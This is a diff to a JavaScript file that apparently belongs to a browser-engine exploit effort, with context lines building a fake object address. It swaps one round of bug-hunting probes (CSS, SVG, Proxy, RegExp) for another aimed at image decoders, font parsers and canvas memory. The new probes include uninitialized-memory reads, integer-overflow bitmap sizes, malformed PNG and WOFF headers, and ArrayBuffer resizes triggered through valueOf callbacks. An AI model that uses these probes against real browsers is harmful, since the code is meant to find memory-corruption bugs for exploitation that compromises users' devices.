@@ -443,359 +443,230 @@ var arw = {
     var fake_addr = container_addr.add(0x10);
     logger.debug('fake_addr=' + fake_addr);
 
-    // --- CSS/CANVAS/RENDERING PIPELINE BUGS (v58) ---
-    // v57: Array callback abuse ALL SAFE. JSC runtime fully hardened.
-    // Pivot: rendering pipeline (CSS, Canvas2D, fonts, SVG, animations)
+    // --- IMAGE DECODER / FONT PARSER / CANVAS HEAP (v59) ---
+    // v58: CSS/SVG/Canvas rendering ALL SAFE. WeakRef/FR no GC.
+    // Focus: image decoders, font parsers, Canvas uninit, ImageData+RAB
 
-    // === Probe: Canvas2D, rAF, fonts ===
-    logger.info('=== Probe: rendering ===');
-    (function() {
-      var c = document.createElement('canvas');
-      var ctx = c.getContext('2d');
-      logger.info('Canvas2D=' + (ctx ? 'YES' : 'null'));
-      logger.info('rAF=' + (typeof requestAnimationFrame));
-      logger.info('cRAF=' + (typeof cancelAnimationFrame));
-      logger.info('FontFace=' + (typeof FontFace));
-      logger.info('createImageBitmap=' + (typeof createImageBitmap));
-      logger.info('OffscreenCanvas=' + (typeof OffscreenCanvas));
-      logger.info('Path2D=' + (typeof Path2D));
-      logger.info('SVGElement=' + (typeof SVGElement));
-      logger.info('IntersectionObserver=' + (typeof IntersectionObserver));
-      logger.info('ResizeObserver=' + (typeof ResizeObserver));
-      logger.info('MutationObserver=' + (typeof MutationObserver));
-      if (ctx) {
-        logger.info('maxTexSize: w=' + c.width + ' h=' + c.height);
-        try {
-          c.width = 32768; c.height = 1;
-          ctx = c.getContext('2d');
-          logger.info('canvas32k=' + (ctx ? 'OK' : 'null'));
-        } catch(e) { logger.info('canvas32k err: ' + e.message); }
-      }
-    })();
-
-    // === Test 1: Canvas2D extreme getImageData ===
-    logger.info('=== Test 1: Canvas2D extreme ===');
+    // === Test 1: Canvas uninitialized memory leak ===
+    logger.info('=== Test 1: Canvas uninit heap ===');
     (function() {
       try {
         var c = document.createElement('canvas');
-        c.width = 4096; c.height = 4096;
+        c.width = 200; c.height = 200;
+        var ctx = c.getContext('2d');
+        if (!ctx) { logger.info('no canvas'); return; }
+        var id = ctx.getImageData(-100, -100, 400, 400);
+        var nonZero = 0;
+        var samples = [];
+        for (var i = 0; i < id.data.length; i++) {
+          if (id.data[i] !== 0) {
+            nonZero++;
+            if (samples.length < 10) samples.push(i + ':' + id.data[i]);
+          }
+        }
+        logger.info('uninit: total=' + id.data.length + ' nonZero=' + nonZero);
+        if (nonZero > 0) logger.info('uninit samples: ' + samples.join(','));
+        var c2 = document.createElement('canvas');
+        c2.width = 1000; c2.height = 1;
+        var ctx2 = c2.getContext('2d');
+        var id2 = ctx2.getImageData(0, 0, 1000, 1);
+        var nz2 = 0;
+        for (var j = 0; j < id2.data.length; j++) if (id2.data[j] !== 0) nz2++;
+        logger.info('fresh canvas: nonZero=' + nz2);
+      } catch(e) { logger.info('uninit err: ' + e.message); }
+    })();
+
+    // === Test 2: createImageBitmap integer overflow ===
+    logger.info('=== Test 2: createImageBitmap overflow ===');
+    (function() {
+      try {
+        var c = document.createElement('canvas');
+        c.width = 10; c.height = 10;
         var ctx = c.getContext('2d');
         if (!ctx) { logger.info('no canvas'); return; }
         ctx.fillStyle = '#FF0000';
-        ctx.fillRect(0, 0, 4096, 4096);
-        var id = ctx.getImageData(0, 0, 4096, 1);
-        logger.info('imgData: len=' + id.data.length + ' [0]=' + id.data[0] + ' [3]=' + id.data[3]);
-
-        try {
-          var id2 = ctx.getImageData(-1, -1, 4098, 3);
-          logger.info('negCoord: len=' + id2.data.length);
-        } catch(e) {
-          logger.info('negCoord err: ' + e.message);
-        }
-
-        try {
-          ctx.putImageData(id, -2048, 0);
-          logger.info('putNeg: OK');
-        } catch(e) {
-          logger.info('putNeg err: ' + e.message);
-        }
-
-        try {
-          var id3 = ctx.getImageData(0, 0, 0x7FFFFFFF, 1);
-          logger.info('hugeGet: len=' + id3.data.length);
-        } catch(e) {
-          logger.info('hugeGet err: ' + e.message);
-        }
-      } catch(e) {
-        logger.info('canvas err: ' + e.message);
-      }
+        ctx.fillRect(0, 0, 10, 10);
+        var tests = [
+          ['huge', {resizeWidth:0x7FFFFFFF, resizeHeight:1}],
+          ['neg', {resizeWidth:-1, resizeHeight:1}],
+          ['zero', {resizeWidth:0, resizeHeight:0}]
+        ];
+        tests.forEach(function(t) {
+          createImageBitmap(c, 0, 0, 10, 10, t[1])
+            .then(function(bmp) { logger.info('cIB ' + t[0] + ': OK w=' + bmp.width + ' h=' + bmp.height); })
+            .catch(function(e) { logger.info('cIB ' + t[0] + ': ' + e.message.substring(0,60)); });
+        });
+        createImageBitmap(c, 5, 5, 100, 100)
+          .then(function(bmp) {
+            var tc = document.createElement('canvas');
+            tc.width = bmp.width; tc.height = bmp.height;
+            var tctx = tc.getContext('2d');
+            tctx.drawImage(bmp, 0, 0);
+            var td = tctx.getImageData(0, 0, Math.min(bmp.width, 20), 1);
+            var nz = 0;
+            for (var i = 0; i < td.data.length; i++) if (td.data[i] !== 0) nz++;
+            logger.info('cIB oob: w=' + bmp.width + ' h=' + bmp.height + ' nz=' + nz + '/' + td.data.length);
+          })
+          .catch(function(e) { logger.info('cIB oob: ' + e.message.substring(0,60)); });
+      } catch(e) { logger.info('cIB err: ' + e.message); }
     })();
 
-    // === Test 2: Canvas drawImage with huge source rect ===
-    logger.info('=== Test 2: drawImage OOB ===');
+    // === Test 3: Malformed PNG via createImageBitmap ===
+    logger.info('=== Test 3: malformed PNG ===');
+    (function() {
+      function mkPNG(w, h) {
+        return new Uint8Array([0x89,0x50,0x4E,0x47,0x0D,0x0A,0x1A,0x0A,
+          0x00,0x00,0x00,0x0D,0x49,0x48,0x44,0x52,
+          (w>>24)&0xFF,(w>>16)&0xFF,(w>>8)&0xFF,w&0xFF,
+          (h>>24)&0xFF,(h>>16)&0xFF,(h>>8)&0xFF,h&0xFF,
+          0x08,0x02,0x00,0x00,0x00,0x00,0x00,0x00,0x00]);
+      }
+      [['huge',0x7FFFFFFF,1],['neg',0xFFFFFFFF,0xFFFFFFFF],['zero',0,0],['64k',0x10000,0x10000]].forEach(function(t) {
+        var blob = new Blob([mkPNG(t[1],t[2])], {type:'image/png'});
+        createImageBitmap(blob)
+          .then(function(b) { logger.info('png ' + t[0] + ': OK w=' + b.width); })
+          .catch(function(e) { logger.info('png ' + t[0] + ': ' + e.message.substring(0,60)); });
+      });
+    })();
+
+    // === Test 4: FontFace malformed data ===
+    logger.info('=== Test 4: FontFace malformed ===');
+    (function() {
+      [['empty',new ArrayBuffer(0)],
+       ['garbage',new Uint8Array(1024).buffer],
+       ['truncWoff',new Uint8Array([0x77,0x4F,0x46,0x46,0,1,0,0,0xFF,0xFF,0xFF,0xFF,0,0x10]).buffer],
+       ['truncWoff2',new Uint8Array([0x77,0x4F,0x46,0x32,0,1,0,0,0xFF,0xFF,0xFF,0xFF,0,0x10]).buffer]
+      ].forEach(function(t) {
+        try {
+          var ff = new FontFace('evil_'+t[0], t[1]);
+          ff.load().then(function() { logger.info('font '+t[0]+': LOADED (!)'); })
+            .catch(function(e) { logger.info('font '+t[0]+': '+e.message.substring(0,60)); });
+        } catch(e) { logger.info('font '+t[0]+' sync: '+e.message.substring(0,60)); }
+      });
+    })();
+
+    // === Test 5: ImageData with Resizable ArrayBuffer ===
+    logger.info('=== Test 5: ImageData+RAB ===');
+    (function() {
+      try {
+        var rab = new ArrayBuffer(400, { maxByteLength: 2000 });
+        var rta = new Uint8ClampedArray(rab);
+        for (var j = 0; j < 400; j++) rta[j] = j & 0xFF;
+        try {
+          var id2 = new ImageData(rta, 100, 1);
+          logger.info('ID RAB: w=' + id2.width + ' same=' + (id2.data.buffer === rab));
+          rab.resize(800);
+          logger.info('ID RAB resize: data.len=' + id2.data.length + ' rab=' + rab.byteLength);
+          var c = document.createElement('canvas');
+          c.width = 100; c.height = 1;
+          var ctx = c.getContext('2d');
+          try { ctx.putImageData(id2, 0, 0); logger.info('ID RAB put: OK'); }
+          catch(e) { logger.info('ID RAB put err: ' + e.message); }
+          rab.resize(100);
+          logger.info('ID RAB shrink: data.len=' + id2.data.length + ' rab=' + rab.byteLength);
+          try { ctx.putImageData(id2, 0, 0); logger.info('ID RAB shrink put: OK (!)'); }
+          catch(e) { logger.info('ID RAB shrink put: ' + e.message); }
+        } catch(e) { logger.info('ID RAB err: ' + e.message); }
+      } catch(e) { logger.info('ID err: ' + e.message); }
+    })();
+
+    // === Test 6: TextDecoder extreme ===
+    logger.info('=== Test 6: TextDecoder ===');
+    (function() {
+      try {
+        var td1 = new TextDecoder('utf-8');
+        var mal = new Uint8Array([0xC0,0xAF,0xE0,0x80,0x80,0xF0,0x80,0x80,0x80,0xFE,0xFF]);
+        var r1 = td1.decode(mal);
+        logger.info('TD overlong: len=' + r1.length);
+        var big = new Uint8Array(1000000);
+        for (var i = 0; i < big.length; i++) big[i] = 0x80;
+        var r2 = td1.decode(big);
+        logger.info('TD 1M invalid: len=' + r2.length);
+        var enc = ['utf-8','utf-16le','utf-16be','iso-8859-1','windows-1252','shift_jis','euc-jp','gb2312','euc-kr'];
+        var sup = [];
+        enc.forEach(function(e) { try { new TextDecoder(e); sup.push(e); } catch(x) {} });
+        logger.info('TD encodings: ' + sup.join(','));
+      } catch(e) { logger.info('TD err: ' + e.message); }
+    })();
+
+    // === Test 7: Intl extreme ===
+    logger.info('=== Test 7: Intl extreme ===');
+    (function() {
+      try {
+        var nf = new Intl.NumberFormat('en', { maximumSignificantDigits: 21 });
+        logger.info('Intl 1e308: len=' + nf.format(1e308).length);
+        logger.info('Intl Inf: ' + nf.format(Infinity));
+        var df = new Intl.DateTimeFormat('en', { year:'numeric',month:'long',day:'numeric' });
+        logger.info('Intl dateMax: ' + df.format(8640000000000000));
+        try { logger.info('Intl dateOvf: ' + df.format(8640000000000001)); }
+        catch(e) { logger.info('Intl dateOvf err: ' + e.message); }
+      } catch(e) { logger.info('Intl err: ' + e.message); }
+    })();
+
+    // === Test 8: putImageData during RAB resize via valueOf ===
+    logger.info('=== Test 8: putImageData+RAB valueOf ===');
+    (function() {
+      try {
+        var rab = new ArrayBuffer(400, { maxByteLength: 2000 });
+        var ta = new Uint8ClampedArray(rab);
+        for (var i = 0; i < 400; i++) ta[i] = 0xFF;
+        var c = document.createElement('canvas');
+        c.width = 100; c.height = 1;
+        var ctx = c.getContext('2d');
+        var evil = { valueOf: function() { rab.resize(100); logger.info('putID valueOf: resized to 100'); return 0; }};
+        try {
+          var id = new ImageData(ta, 100, 1);
+          ctx.putImageData(id, evil, 0);
+          logger.info('putID valueOf: survived');
+          var check = ctx.getImageData(0, 0, 100, 1);
+          var nz = 0;
+          for (var j = 0; j < check.data.length; j++) if (check.data[j] !== 0) nz++;
+          logger.info('putID valueOf: pixels nz=' + nz + '/' + check.data.length);
+        } catch(e) { logger.info('putID valueOf err: ' + e.message); }
+      } catch(e) { logger.info('putID err: ' + e.message); }
+    })();
+
+    // === Test 9: drawImage from resized canvas ===
+    logger.info('=== Test 9: drawImage resize ===');
     (function() {
       try {
         var src = document.createElement('canvas');
         src.width = 100; src.height = 100;
         var sctx = src.getContext('2d');
-        if (!sctx) { logger.info('no canvas'); return; }
-        sctx.fillStyle = '#00FF00';
+        sctx.fillStyle = '#DEADBE';
         sctx.fillRect(0, 0, 100, 100);
-
         var dst = document.createElement('canvas');
-        dst.width = 1000; dst.height = 1;
+        dst.width = 200; dst.height = 1;
         var dctx = dst.getContext('2d');
-
-        dctx.drawImage(src, -50, -50, 200, 200, 0, 0, 1000, 1);
-        var check = dctx.getImageData(0, 0, 100, 1);
-        var nonZero = 0;
-        for (var i = 0; i < 400; i++) {
-          if (check.data[i] !== 0) nonZero++;
-        }
-        logger.info('drawOOB: nonZero=' + nonZero + '/400');
-
-        dctx.drawImage(src, 0, 0, 100, 100, -500, 0, 2000, 1);
-        var check2 = dctx.getImageData(0, 0, 50, 1);
-        logger.info('drawStretch: [0]=' + check2.data[0] + ',' + check2.data[1] + ',' + check2.data[2]);
-      } catch(e) {
-        logger.info('drawImage err: ' + e.message);
-      }
+        src.width = 10;
+        dctx.drawImage(src, 0, 0, 100, 100, 0, 0, 200, 1);
+        var check = dctx.getImageData(0, 0, 200, 1);
+        var nz = 0;
+        for (var i = 0; i < check.data.length; i++) if (check.data[i] !== 0) nz++;
+        logger.info('drawResize: nz=' + nz + '/' + check.data.length);
+      } catch(e) { logger.info('drawResize err: ' + e.message); }
     })();
 
-    // === Test 3: CSS animation removal during rAF ===
-    logger.info('=== Test 3: CSS anim removal ===');
-    (function() {
-      var container = document.createElement('div');
-      container.id = 'anim-test';
-      container.innerHTML = '<style>#anim-test .t{animation:t58 0.1s infinite}@keyframes t58{from{opacity:1}to{opacity:0}}</style>';
-      for (var i = 0; i < 20; i++) {
-        var d = document.createElement('div');
-        d.className = 't';
-        d.textContent = 'anim' + i;
-        container.appendChild(d);
-      }
-      document.body.appendChild(container);
-
-      var step = 0;
-      function tick() {
-        step++;
-        if (step === 1) {
-          container.querySelector('style').textContent = '';
-          var kids = container.querySelectorAll('.t');
-          for (var k = kids.length - 1; k >= 0; k--) kids[k].remove();
-          container.innerHTML = '<span>' + 'X'.repeat(500) + '</span>';
-          requestAnimationFrame(tick);
-        } else if (step === 2) {
-          container.remove();
-          logger.info('animRemoval: survived step=' + step);
-        }
-      }
-      requestAnimationFrame(tick);
-    })();
-
-    // === Test 4: CSS transition + removal ===
-    logger.info('=== Test 4: CSS transition removal ===');
-    (function() {
-      var el = document.createElement('div');
-      el.style.cssText = 'transition:width 0.5s;width:100px;height:10px;background:red;position:absolute;top:-100px;';
-      document.body.appendChild(el);
-      el.offsetHeight;
-      el.style.width = '500px';
-      var transStarted = false;
-      el.addEventListener('transitionstart', function() {
-        transStarted = true;
-        el.remove();
-        document.body.insertAdjacentHTML('beforeend', '<div id="fill4">' + 'Y'.repeat(2000) + '</div>');
-      });
-      setTimeout(function() {
-        logger.info('transRemoval: started=' + transStarted);
-        var f = document.getElementById('fill4');
-        if (f) f.remove();
-      }, 600);
-    })();
-
-    // === Test 5: Proxy.revocable mid-operation ===
-    logger.info('=== Test 5: Proxy.revocable ===');
+    // === Test 10: eval/Function parser extreme ===
+    logger.info('=== Test 10: eval parser ===');
     (function() {
       try {
-        var target = {a:1,b:2,c:3,d:4,e:5};
-        var rv = Proxy.revocable(target, {
-          getOwnPropertyDescriptor: function(t, p) {
-            if (p === 'c') rv.revoke();
-            return Object.getOwnPropertyDescriptor(t, p);
-          }
-        });
-        try {
-          var keys = Object.keys(rv.proxy);
-          logger.info('revoke keys: ' + keys.join(','));
-        } catch(e) {
-          logger.info('revoke keys err: ' + e.message);
-        }
-
-        var rv2 = Proxy.revocable([1,2,3,4,5], {
-          get: function(t, p) {
-            if (p === '2') rv2.revoke();
-            return t[p];
-          }
-        });
-        try {
-          var r2 = Array.prototype.map.call(rv2.proxy, function(x) { return x * 2; });
-          logger.info('revoke map: ' + r2.join(','));
-        } catch(e) {
-          logger.info('revoke map err: ' + e.message);
-        }
-      } catch(e) {
-        logger.info('revocable err: ' + e.message);
-      }
+        var r1 = eval('1' + '+1'.repeat(10000));
+        logger.info('eval deep: ' + r1);
+      } catch(e) { logger.info('eval deep err: ' + e.message); }
+      try {
+        var args = [];
+        for (var j = 0; j < 10000; j++) args.push('a' + j);
+        var fn = new Function(args.join(','), 'return a0 + a9999;');
+        logger.info('Function 10K: OK');
+      } catch(e) { logger.info('Function 10K err: ' + e.message); }
     })();
 
-    // === Test 6: WeakRef + alloc pressure ===
-    logger.info('=== Test 6: WeakRef GC ===');
-    (function() {
-      var refs = [];
-      for (var i = 0; i < 200; i++) {
-        var ab = new ArrayBuffer(256);
-        var dv = new DataView(ab);
-        dv.setUint32(0, 0xCAFE0000 + i, true);
-        dv.setUint32(4, 0xBEEF0000 + i, true);
-        refs.push({ wr: new WeakRef(ab), expected: 0xCAFE0000 + i });
-      }
-      for (var j = 0; j < 50000; j++) new ArrayBuffer(1024);
-
-      var alive = 0, dead = 0, corrupted = 0;
-      for (var k = 0; k < refs.length; k++) {
-        var val = refs[k].wr.deref();
-        if (val) {
-          alive++;
-          var dv2 = new DataView(val);
-          var check = dv2.getUint32(0, true) >>> 0;
-          if (check !== refs[k].expected) {
-            corrupted++;
-            if (corrupted <= 3) logger.info('WR corrupt[' + k + ']: 0x' + check.toString(16) + ' vs 0x' + refs[k].expected.toString(16));
-          }
-        } else {
-          dead++;
-        }
-      }
-      logger.info('WR: alive=' + alive + ' dead=' + dead + ' corrupted=' + corrupted);
-    })();
-
-    // === Test 7: FinalizationRegistry + alloc in callback ===
-    logger.info('=== Test 7: FinalizationRegistry ===');
-    (function() {
-      var frFired = 0;
-      var frBufs = [];
-      var fr = new FinalizationRegistry(function(held) {
-        frFired++;
-        for (var fi = 0; fi < 10; fi++) frBufs.push(new ArrayBuffer(256));
-      });
-      (function() {
-        for (var i = 0; i < 100; i++) {
-          var obj = { data: new ArrayBuffer(128) };
-          fr.register(obj, i);
-        }
-      })();
-      for (var j = 0; j < 100000; j++) new ArrayBuffer(512);
-      logger.info('FR: fired=' + frFired + ' bufs=' + frBufs.length);
-    })();
-
-    // === Test 8: for-in with mutating Proxy ===
-    logger.info('=== Test 8: for-in Proxy ===');
-    (function() {
-      try {
-        var tgt = {a:1, b:2, c:3, d:4, e:5};
-        var callCount = 0;
-        var prx = new Proxy(tgt, {
-          ownKeys: function() { return ['a','b','c','d','e']; },
-          getOwnPropertyDescriptor: function(t, p) {
-            callCount++;
-            if (p === 'c') {
-              delete tgt.d;
-              delete tgt.e;
-              tgt.f = new ArrayBuffer(64);
-              tgt.g = new ArrayBuffer(64);
-            }
-            return { value: tgt[p], enumerable: true, configurable: true };
-          }
-        });
-        var collected = [];
-        for (var k in prx) {
-          collected.push(k + '=' + prx[k]);
-        }
-        logger.info('forin: ' + collected.join(', '));
-        logger.info('forin: calls=' + callCount + ' f=' + tgt.f);
-      } catch(e) {
-        logger.info('forin err: ' + e.message);
-      }
-    })();
-
-    // === Test 9: RegExp extreme ===
-    logger.info('=== Test 9: RegExp extreme ===');
-    (function() {
-      try {
-        var re1 = new RegExp('(' + 'a?'.repeat(25) + ')(' + 'a'.repeat(25) + ')');
-        var t0 = Date.now();
-        var m1 = re1.test('a'.repeat(25));
-        var t1 = Date.now();
-        logger.info('re backtrack: match=' + m1 + ' time=' + (t1-t0) + 'ms');
-      } catch(e) {
-        logger.info('re backtrack err: ' + e.message);
-      }
-
-      try {
-        var re2 = new RegExp('(.{1,100}){1,100}$');
-        var t2 = Date.now();
-        var m2 = re2.test('a'.repeat(100) + '!');
-        var t3 = Date.now();
-        logger.info('re nested: match=' + m2 + ' time=' + (t3-t2) + 'ms');
-      } catch(e) {
-        logger.info('re nested err: ' + e.message);
-      }
-
-      try {
-        var re3 = new RegExp('a'.repeat(65536));
-        var m3 = re3.test('a'.repeat(65536));
-        logger.info('re huge: match=' + m3);
-      } catch(e) {
-        logger.info('re huge err: ' + e.message);
-      }
-
-      try {
-        var str9 = 'A';
-        var evil9 = { [Symbol.toPrimitive]: function() { return str9; }, toString: function() { return str9; } };
-        var re4 = /test/g;
-        re4.lastIndex = evil9;
-        str9 = 'x'.repeat(100000);
-        var m4 = re4.exec('test');
-        logger.info('re toPrim: match=' + (m4 ? m4[0] : 'null'));
-      } catch(e) {
-        logger.info('re toPrim err: ' + e.message);
-      }
-    })();
-
-    // === Test 10: SVG filter chain ===
-    logger.info('=== Test 10: SVG filter ===');
-    (function() {
-      try {
-        var svgNS = 'http://www.w3.org/2000/svg';
-        var svg = document.createElementNS(svgNS, 'svg');
-        svg.setAttribute('width', '100');
-        svg.setAttribute('height', '100');
-        svg.style.position = 'absolute';
-        svg.style.top = '-200px';
-
-        var filter = document.createElementNS(svgNS, 'filter');
-        filter.setAttribute('id', 'evil-filter');
-        for (var i = 0; i < 20; i++) {
-          var fe = document.createElementNS(svgNS, 'feGaussianBlur');
-          fe.setAttribute('in', i === 0 ? 'SourceGraphic' : 'r' + (i-1));
-          fe.setAttribute('result', 'r' + i);
-          fe.setAttribute('stdDeviation', '100');
-          filter.appendChild(fe);
-        }
-        svg.appendChild(filter);
-
-        var rect = document.createElementNS(svgNS, 'rect');
-        rect.setAttribute('width', '100');
-        rect.setAttribute('height', '100');
-        rect.setAttribute('filter', 'url(#evil-filter)');
-        svg.appendChild(rect);
-        document.body.appendChild(svg);
-
-        requestAnimationFrame(function() {
-          svg.remove();
-          logger.info('SVG filter: survived');
-        });
-      } catch(e) {
-        logger.info('SVG filter err: ' + e.message);
-      }
-    })();
-
-    // Allow async tests (3,4,10) to complete
+    // Allow async tests to complete
     setTimeout(function() {
       logger.info('=== async tests done ===');
-      throw new Error('v58 rendering pipeline test complete');
-    }, 1500);
+      throw new Error('v59 image/font/canvas heap test complete');
+    }, 3000);
   },
   view: function(addr) {
     if (addr.eq(0)) throw new Error('Empty addr');
